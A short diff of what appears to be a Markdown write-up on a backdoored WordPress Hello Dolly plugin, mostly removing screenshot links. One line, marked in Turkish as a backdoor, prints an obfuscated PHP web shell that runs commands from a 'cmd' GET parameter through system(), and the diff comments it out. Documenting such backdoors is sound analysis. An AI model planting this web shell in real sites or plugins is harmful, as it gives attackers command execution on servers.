@@ -12,7 +12,7 @@
 
 <img width="762" height="502" alt="image" src="https://github.com/user-attachments/assets/159f47d8-38cd-4c46-9795-8f8b6ed410f9" />
 
-<img width="730" height="115" alt="image" src="https://github.com/user-attachments/assets/2f7b2de6-fb92-46dc-b3f8-e4d93949d164" />
+
 <img width="957" height="663" alt="image" src="https://github.com/user-attachments/assets/0850938d-cff2-4d73-9caf-869993504918" />
 <img width="950" height="308" alt="image" src="https://github.com/user-attachments/assets/0e6d524b-097e-41ff-80dd-c0dc1fef7469" />
 <img width="1901" height="865" alt="image" src="https://github.com/user-attachments/assets/3d1e5d36-3db7-4407-8e6e-0e83a224f8a1" />
@@ -111,7 +111,7 @@ function hello_dolly() {
 	);
 }
 
-    *bu kodda backdoor scripti var  eval(base64_decode(if (isset($_GET["\143\155\x64"])) { system($_GET["\143\x6d\144"]); }));* 
+   // *bu kodda backdoor scripti var  eval(base64_decode(if (isset($_GET["\143\155\x64"])) { system($_GET["\143\x6d\144"]); }));* 
 
 // Now we set that function up to execute when the admin_notices action is called.
 add_action( 'admin_notices', 'hello_dolly' );
